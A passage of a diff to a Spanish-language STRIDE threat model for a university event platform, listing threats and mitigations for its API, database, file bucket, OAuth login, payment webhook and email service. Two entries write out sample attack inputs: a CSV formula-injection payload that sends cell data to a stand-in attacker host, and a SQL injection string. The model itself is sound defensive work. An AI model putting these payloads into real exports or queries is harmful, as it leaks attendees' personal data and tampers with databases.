+                  "mitigation": "[Mitigar] WAF/CDN delante de la API con límites por IP, rate limiting por usuario en inscripción y pago, captcha o prueba de trabajo en picos, caché del catálogo en el CDN, autoescalado con tope y cola de espera para inscripciones. (ASVS V11.1.4, V13.1.1)",
+                  "modelType": "STRIDE",
+                  "id": "202c1c0d-d823-5ba3-9009-537015e5a5e9"
+                },
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T25 - Un atacante explota una vulnerabilidad en una dependencia de la API (R...",
+                  "type": "Elevation of privilege",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Un atacante explota una vulnerabilidad en una dependencia de la API (RCE) y, como el contenedor corre como root con una cuenta de servicio de nube de permisos amplios, pasa a leer el bucket y la BD y a obtener secretos de otras integraciones.",
+                  "mitigation": "[Mitigar] Imagen mínima ejecutada como usuario no root con sistema de archivos de solo lectura; rol de nube con mínimo privilegio (solo los objetos y tablas necesarios); SCA continuo (Dependency-Check/Dependency-Track) con SBOM; verificar la configuración del contenedor con IaC (Checkov). (ASVS V14.2.1, V4.1.3, V14.1.3)",
+                  "modelType": "STRIDE",
+                  "id": "f76cf212-145e-556c-96f6-f91b33805b49"
+                }
+              ],
+              "hasOpenThreats": true,
+              "handlesCardPayment": false,
+              "handlesGoodsOrServices": false,
+              "isWebApplication": true,
+              "privilegeLevel": ""
+            }
+          },
+          {
+            "position": {
+              "x": 1010,
+              "y": 140
+            },
+            "size": {
+              "width": 170,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "PostgreSQL (usuarios, eventos, inscripciones, pagos)"
+              },
+              "topLine": {
+                "stroke": "red",
+                "strokeWidth": 3,
+                "strokeDasharray": null
+              },
+              "bottomLine": {
+                "stroke": "red",
+                "strokeWidth": 3,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "store",
+            "zIndex": 14,
+            "id": "539defb0-da23-5f32-a438-24dd25662ece",
+            "data": {
+              "type": "tm.Store",
+              "name": "PostgreSQL (usuarios, eventos, inscripciones, pagos)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [
+                {
+                  "status": "Open",
+                  "severity": "High",
+                  "title": "T19 - Un snapshot o respaldo de la base de datos queda sin cifrar o la insta...",
+                  "type": "Information disclosure",
+                  "description": "[Riesgo Alto | Impacto Alta x Probabilidad Media] Un snapshot o respaldo de la base de datos queda sin cifrar o la instancia PostgreSQL es alcanzable desde internet con credenciales débiles; un atacante lee usuarios, correos, carnés y registros de pago.",
+                  "mitigation": "[Mitigar] Instancia en subred privada sin IP pública, grupo de seguridad que solo permite al servicio de la API, cifrado en reposo y de respaldos, TLS obligatorio, credenciales de BD en gestor de secretos y rotadas; verificar la plantilla de IaC con Checkov antes de desplegar. (ASVS V8.3.4, V9.2.1, V6.4.1)",
+                  "modelType": "STRIDE",
+                  "id": "32a165dc-a812-5334-8b9d-f2df679da74f"
+                }
+              ],
+              "hasOpenThreats": true,
+              "isALog": false,
+              "storesCredentials": true,
+              "isEncrypted": true,
+              "isSigned": false
+            }
+          },
+          {
+            "position": {
+              "x": 1010,
+              "y": 560
+            },
+            "size": {
+              "width": 170,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Bucket de objetos (afiches y CSV)"
+              },
+              "topLine": {
+                "stroke": "#333333",
+                "strokeWidth": 3,
+                "strokeDasharray": null
+              },
+              "bottomLine": {
+                "stroke": "#333333",
+                "strokeWidth": 3,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "store",
+            "zIndex": 15,
+            "id": "3e50ab27-1999-5ae8-9365-8f1170585fcc",
+            "data": {
+              "type": "tm.Store",
+              "name": "Bucket de objetos (afiches y CSV)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "isALog": false,
+              "storesCredentials": false,
+              "isEncrypted": false,
+              "isSigned": false
+            }
+          },
+          {
+            "position": {
+              "x": 1290,
+              "y": 40
+            },
+            "size": {
+              "width": 170,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Microsoft Entra ID (OAuth 2.0)"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 16,
+            "id": "f7e479f9-b173-5d44-a4de-5bc2baf1aa09",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Microsoft Entra ID (OAuth 2.0)",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": true
+            }
+          },
+          {
+            "position": {
+              "x": 1290,
+              "y": 250
+            },
+            "size": {
+              "width": 170,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Pasarela de pagos"
+              },
+              "body": {
+                "stroke": "#333333",
+                "strokeWidth": 1.5,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 17,
+            "id": "51964332-d2fb-58f3-8696-c6643a7fc642",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Pasarela de pagos",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
+              "threats": [],
+              "hasOpenThreats": false,
+              "providesAuthentication": false
+            }
+          },
+          {
+            "position": {
+              "x": 1290,
+              "y": 420
+            },
+            "size": {
+              "width": 170,
+              "height": 70
+            },
+            "attrs": {
+              "text": {
+                "text": "Servicio de correo"
+              },
+              "body": {
+                "stroke": "red",
+                "strokeWidth": 3,
+                "strokeDasharray": null
+              }
+            },
+            "visible": true,
+            "shape": "actor",
+            "zIndex": 18,
+            "id": "70049910-3fba-5245-8eee-4adfa59e6508",
+            "data": {
+              "type": "tm.Actor",
+              "name": "Servicio de correo",
+              "description": "",
+              "isTrustBoundary": false,
+              "outOfScope": false,
+              "reasonOutOfScope": "",
               "threats": [
                 {
                   "status": "Open",
                   "severity": "Low",
-                  "title": "T14 · Un asistente afirma que nunca recibió el correo con su QR o que no pid…",
+                  "title": "T14 - Un asistente afirma que nunca recibió el correo con su QR o que no pid...",
                   "type": "Repudiation",
-                  "description": "[Riesgo Bajo · Impacto Baja × Probabilidad Media] Un asistente afirma que nunca recibió el correo con su QR o que no pidió el restablecimiento de contraseña; EventosU no cuenta con acuse de entrega del servicio de correo y no puede demostrar el envío.",
-                  "mitigation": "[Aceptar] ACEPTADA: no se implementan acuses de entrega. El usuario puede volver a descargar el QR desde 'Mis entradas'; se registra el ID de mensaje devuelto por el proveedor. Responsable: Líder de Producto de EventosU. Revisión: trimestral (próxima 2027-03-31). (ASVS n/a)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "eb87ea65-8904-5cd3-887e-03f0e6e4c5a1"
-              },
-              "target": {
-                "id": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
-              },
-              "vertices": [],
-              "id": "ccf890e6-da5e-529e-a690-c01445873401",
-              "z": 15,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F1 Bundle React (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
+                  "description": "[Riesgo Bajo | Impacto Baja x Probabilidad Media] Un asistente afirma que nunca recibió el correo con su QR o que no pidió el restablecimiento de contraseña; EventosU no cuenta con acuse de entrega del servicio de correo y no puede demostrar el envío.",
+                  "mitigation": "[Aceptar] ACEPTADA: no se implementan acuses de entrega. El usuario puede volver a descargar el QR desde 'Mis entradas'; se registra el ID de mensaje devuelto por el proveedor. Responsable: Líder de Producto de EventosU. Revisión: trimestral (próxima 2027-03-31). (ASVS n/a)",
+                  "modelType": "STRIDE",
+                  "id": "0e3625fe-565b-59fe-bede-634037832373"
                 }
               ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B2→B1",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "69433893-3243-5a71-8f99-78c43c9e96f7"
-              },
-              "target": {
-                "id": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
-              },
-              "vertices": [],
-              "id": "e2b7f738-a1af-5853-b636-572725d9f81a",
-              "z": 16,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F2 Navegación e inscripción (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": false,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: -",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "c2cd0154-aa30-5fa6-bfe7-c64a32f7a426"
-              },
-              "target": {
-                "id": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
-              },
-              "vertices": [],
-              "id": "cda3855a-6be0-5b96-ba7f-831536eb649c",
-              "z": 17,
               "hasOpenThreats": true,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F3 Subida de afiche y exportar CSV (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": false,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: -",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T24 · Un organizador cambia el parámetro evento_id en la solicitud de export…",
-                  "type": "Elevation of privilege",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Un organizador cambia el parámetro evento_id en la solicitud de exportación de CSV por el de otro organizador (acceso horizontal); la API valida el rol 'organizador' pero no que el evento le pertenezca, y obtiene los inscritos de eventos ajenos.",
-                  "mitigation": "[Mitigar] Comprobar en la consulta que el evento pertenece al organizador de la sesión (organizador_id = sesión) o tiene permiso explícito; pruebas automatizadas con dos organizadores; registrar toda exportación con usuario, evento y número de filas. (ASVS V4.2.1, V4.1.3, V7.2.1)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "0f0f08eb-b906-54de-92ad-06931ae4ca6c"
-              },
-              "target": {
-                "id": "94d8da0b-b543-5288-8e2e-f75b9b3ce5fc"
-              },
-              "vertices": [],
-              "id": "afc564e3-b228-5c6c-af56-fa2d335b15ae",
-              "z": 18,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F4 Gestión de usuarios y reportes (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": false,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: -",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
-              },
-              "target": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "vertices": [],
-              "id": "a0fe32ad-f19b-55d6-bd7d-6d497ad4c6fb",
-              "z": 19,
-              "hasOpenThreats": true,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F5 Registro, login, inscripción y gestión (HTTPS, JSON + JWT)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B1→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T07 · Un estudiante abre las herramientas del navegador y modifica el JSON d…",
-                  "type": "Tampering",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Un estudiante abre las herramientas del navegador y modifica el JSON de la inscripción (precio, moneda o ID de evento) antes de enviarlo; si la API confía en esos campos, crea una inscripción de un congreso de pago con el monto de un taller gratuito o con precio 0.",
-                  "mitigation": "[Mitigar] La API ignora cualquier precio, moneda o descuento del cliente: calcula el monto desde la tabla de eventos en la BD al crear la sesión de pago, y valida el esquema de entrada con allowlist (rechaza campos desconocidos). (ASVS V4.1.1, V5.3.4, V11.1.1)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "94d8da0b-b543-5288-8e2e-f75b9b3ce5fc"
-              },
-              "target": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "vertices": [],
-              "id": "0cd8a740-49ed-57bb-99d9-b83ab7ae2f3c",
-              "z": 20,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F6 Operaciones de admin (HTTPS, JSON + JWT)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B1→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "e32621c9-d812-50a0-9b00-813bab8e7ec0"
-              },
-              "target": {
-                "id": "f7e479f9-b173-5d44-a4de-5bc2baf1aa09"
-              },
-              "vertices": [
-                {
-                  "x": 375,
-                  "y": 28
-                },
-                {
-                  "x": 1375,
-                  "y": 28
-                }
-              ],
-              "id": "6d6761f8-6363-58c3-9c4a-ab9620d88ab8",
-              "z": 21,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F7 Redirección de login OAuth 2.0 / OIDC (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B1→B4",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "f7e479f9-b173-5d44-a4de-5bc2baf1aa09"
-              },
-              "target": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "vertices": [
-                {
-                  "x": 1245,
-                  "y": 85
-                },
-                {
-                  "x": 930,
-                  "y": 85
-                },
-                {
-                  "x": 930,
-                  "y": 338
-                }
-              ],
-              "id": "35413d28-0db7-5d1c-8220-65f46388e544",
-              "z": 22,
-              "hasOpenThreats": true,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F8 Código de autorización e id_token (HTTPS, callback)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B4→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T04 · Un atacante inicia el flujo OAuth con un 'state' predecible o sin PKCE…",
-                  "type": "Spoofing",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Un atacante inicia el flujo OAuth con un 'state' predecible o sin PKCE y entrega a la víctima un enlace con su propio código de autorización (login CSRF / inyección de código) o aprovecha un redirect_uri demasiado permisivo para capturar el código; la API crea una sesión con la identidad equivocada.",
-                  "mitigation": "[Mitigar] Usar Authorization Code + PKCE, 'state' y 'nonce' aleatorios atados a la sesión, redirect_uri registrado con coincidencia exacta, validar firma, 'iss', 'aud' y 'exp' del id_token y restringir al tenant de la universidad. (ASVS V5.1.5, V3.2.1, V1.2.4)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "target": {
-                "id": "539defb0-da23-5f32-a438-24dd25662ece"
-              },
-              "vertices": [],
-              "id": "8944d36b-77b5-5f4a-b9cf-f005062c5a44",
-              "z": 23,
-              "hasOpenThreats": true,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F9 Consultas SQL (TLS, SQL)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": false,
-              "isEncrypted": true,
-              "protocol": "TLS/SQL",
-              "description": "Cruza: B2→B3",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T10 · Un atacante envía en el buscador de eventos o en un campo de inscripci…",
-                  "type": "Tampering",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Un atacante envía en el buscador de eventos o en un campo de inscripción una cadena como ' OR 1=1 --; si la API arma la consulta por concatenación, modifica la consulta SQL y puede leer, alterar (marcar pagos) o borrar registros de la base.",
-                  "mitigation": "[Mitigar] Consultas parametrizadas/ORM, validación de entrada con allowlist, usuario de BD de la API con privilegios mínimos (sin DROP ni acceso a tablas que no usa); verificar con SAST en cada PR y DAST contra staging. (ASVS V5.3.4, V5.1.3, V4.1.3)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "target": {
-                "id": "3e50ab27-1999-5ae8-9365-8f1170585fcc"
-              },
-              "vertices": [],
-              "id": "164601ec-830f-5b24-9bf5-77fc0a5c1304",
-              "z": 24,
-              "hasOpenThreats": true,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F10 Afiche y CSV exportado (HTTPS, API de objetos)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": false,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B2→B3",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "Medium",
-                  "title": "T09 · Un organizador malicioso (o una cuenta de organizador comprometida) su…",
-                  "type": "Tampering",
-                  "description": "[Riesgo Medio · Impacto Media × Probabilidad Media] Un organizador malicioso (o una cuenta de organizador comprometida) sube como afiche un SVG o HTML con JavaScript, o un archivo políglota; al servirse desde el CDN/bucket, ejecuta XSS en el navegador de cada visitante que ve el catálogo y roba sus tokens de sesión.",
-                  "mitigation": "[Mitigar] Permitir solo PNG/JPEG/WebP verificando magic bytes, volver a codificar la imagen en el servidor, límite de 5 MB, nombres aleatorios, servir desde un dominio distinto al de la app con 'Content-Type' fijo, 'X-Content-Type-Options: nosniff' y 'Content-Disposition'. (ASVS V12.1.1, V12.2.1, V12.4.1)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "Medium",
-                  "title": "T11 · Un asistente se inscribe con el nombre '=HYPERLINK(\"http://evil…",
-                  "type": "Tampering",
-                  "description": "[Riesgo Medio · Impacto Media × Probabilidad Media] Un asistente se inscribe con el nombre '=HYPERLINK(\"http://evil.test/?d=\"&B2,\"clic\")' y el organizador exporta el CSV y lo abre en Excel; la fórmula se ejecuta y envía a un servidor del atacante los correos y teléfonos de otras filas, o ejecuta contenido en la máquina del organizador.",
-                  "mitigation": "[Mitigar] Al generar el CSV, neutralizar celdas que empiecen con '=', '+', '-', '@', tab o retorno de carro (anteponer comilla simple) y escapar comillas; prueba unitaria con payloads de fórmula; documentar al organizador que abra el archivo como texto. (ASVS V5.2.3, V5.1.3)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T15 · Al exportar el CSV (nombre, correo, carné, teléfono) la API lo guarda …",
-                  "type": "Information disclosure",
-                  "description": "[Riesgo Crítico · Impacto Alta × Probabilidad Alta] Al exportar el CSV (nombre, correo, carné, teléfono) la API lo guarda en el bucket con una ruta predecible (/exports/evento-12.csv) y el bucket permite lectura pública o por enlace sin expiración; cualquiera que adivine la ruta o reciba el enlace descarga la lista completa de inscritos.",
-                  "mitigation": "[Mitigar] Bucket privado con 'bloquear acceso público'; el CSV se genera bajo demanda con nombre aleatorio y se entrega mediante URL prefirmada de 5 minutos tras autenticar al organizador del evento; borrar el CSV a las 24 h (regla de ciclo de vida); reducir columnas (sin teléfono por defecto); registrar cada exportación. (ASVS V4.2.1, V8.3.4, V12.4.1)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "3e50ab27-1999-5ae8-9365-8f1170585fcc"
-              },
-              "target": {
-                "id": "c2cd0154-aa30-5fa6-bfe7-c64a32f7a426"
-              },
-              "vertices": [
-                {
-                  "x": 1095,
-                  "y": 790
-                },
-                {
-                  "x": 240,
-                  "y": 790
-                },
-                {
-                  "x": 240,
-                  "y": 215
-                }
-              ],
-              "id": "6e4205a3-8e25-5104-b716-ff884edc2a10",
-              "z": 25,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F11 Descarga de CSV con URL prefirmada (HTTPS)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B3→B1",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "target": {
-                "id": "51964332-d2fb-58f3-8696-c6643a7fc642"
-              },
-              "vertices": [],
-              "id": "7bc18b39-1db1-50f6-94c1-0580655a8e89",
-              "z": 26,
-              "hasOpenThreats": false,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F12 Crear sesión de pago (HTTPS, JSON)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B2→B4",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasNoOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasNoOpenThreats isInScope"
-                }
-              }
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "51964332-d2fb-58f3-8696-c6643a7fc642"
-              },
-              "target": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "vertices": [],
-              "id": "7af8e12d-464b-574e-89a1-600643d1f01c",
-              "z": 27,
-              "hasOpenThreats": true,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F13 Webhook de pago (HTTPS, JSON)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B4→B2",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T01 · Un atacante externo que descubre la URL pública del webhook (ruta típi…",
-                  "type": "Spoofing",
-                  "description": "[Riesgo Crítico · Impacto Alta × Probabilidad Alta] Un atacante externo que descubre la URL pública del webhook (ruta típica como /webhooks/pago) envía por HTTPS un POST JSON falso con 'pago_confirmado' y el ID de su propia inscripción; la API la marca como pagada y le envía el QR por correo. Obtiene entradas gratis sin pasar por la pasarela.",
-                  "mitigation": "[Mitigar] Verificar la firma HMAC-SHA256 del cuerpo crudo con el secreto de la pasarela (guardado en gestor de secretos) con comparación de tiempo constante; rechazar si el timestamp difiere más de 5 min; antes de marcar 'pagada', consultar el estado del pago a la pasarela por API (confirmación servidor-a-servidor); responder 200 solo tras validar. (ASVS V6.2.8, V11.1.1, V2.10.4)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T08 · Un atacante (o un reintento de la pasarela) reenvía un webhook legítim…",
-                  "type": "Tampering",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Un atacante (o un reintento de la pasarela) reenvía un webhook legítimo capturado de un pago pequeño, cambiando el ID de inscripción o repitiéndolo, para que la API marque como pagada una inscripción cara; o altera el monto en el cuerpo si la firma no cubre todo el mensaje.",
-                  "mitigation": "[Mitigar] Guardar el ID de evento de la pasarela y rechazar duplicados (idempotencia); la firma debe cubrir el cuerpo completo; comparar monto y moneda del evento contra la inscripción en la BD antes de marcarla pagada; conciliación diaria con el reporte de la pasarela. (ASVS V11.1.1, V11.1.4, V7.2.1)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Flow",
-              "size": {
-                "width": 10,
-                "height": 10
-              },
-              "smooth": true,
-              "source": {
-                "id": "049f3edf-5517-581b-815a-6e257216b075"
-              },
-              "target": {
-                "id": "70049910-3fba-5245-8eee-4adfa59e6508"
-              },
-              "vertices": [],
-              "id": "05807e03-4ccd-533a-afdd-595ae60a1957",
-              "z": 28,
-              "hasOpenThreats": true,
-              "labels": [
-                {
-                  "position": 0.5,
-                  "attrs": {
-                    "text": {
-                      "text": "F14 Envío de QR y restablecimiento (HTTPS, API de correo)",
-                      "font-weight": "400",
-                      "font-size": "small"
-                    }
-                  }
-                }
-              ],
-              "isPublicNetwork": true,
-              "isEncrypted": true,
-              "protocol": "HTTPS",
-              "description": "Cruza: B2→B4",
-              "attrs": {
-                ".marker-target": {
-                  "class": "marker-target hasOpenThreats isInScope"
-                },
-                ".connection": {
-                  "class": "connection hasOpenThreats isInScope"
-                }
-              },
-              "threats": [
-                {
-                  "status": "Open",
-                  "severity": "High",
-                  "title": "T06 · Un atacante solicita el restablecimiento de contraseña de una cuenta v…",
-                  "type": "Spoofing",
-                  "description": "[Riesgo Alto · Impacto Alta × Probabilidad Media] Un atacante solicita el restablecimiento de contraseña de una cuenta víctima; si el enlace contiene un token corto o predecible, o no caduca, lo adivina o lo reutiliza y fija una contraseña nueva, tomando la cuenta.",
-                  "mitigation": "[Mitigar] Token de 128 bits aleatorio (CSPRNG), de un solo uso, caducidad de 15 minutos, almacenado con hash; mensaje genérico ('si el correo existe, enviamos un enlace'); invalidar sesiones al cambiar la contraseña. (ASVS V2.5.6, V6.3.1, V7.4.1)"
-                },
-                {
-                  "status": "Open",
-                  "severity": "Medium",
-                  "title": "T22 · Un atacante solicita en bucle el restablecimiento de contraseña o el r…",
-                  "type": "Denial of service",
-                  "description": "[Riesgo Medio · Impacto Media × Probabilidad Media] Un atacante solicita en bucle el restablecimiento de contraseña o el reenvío de QR para cuentas ajenas (o con correos masivos); se agota la cuota del servicio de correo y los correos con QR de compradores reales no se envían; además, la víctima recibe spam.",
-                  "mitigation": "[Mitigar] Límites por cuenta y por IP (3 solicitudes/hora), captcha en formularios de correo, cola con prioridad para correos transaccionales de QR frente a los de restablecimiento, alerta al 80 % de la cuota del proveedor. (ASVS V11.1.4, V2.5.6)"
-                }
-              ]
-            },
-            {
-              "type": "tm.Flow",
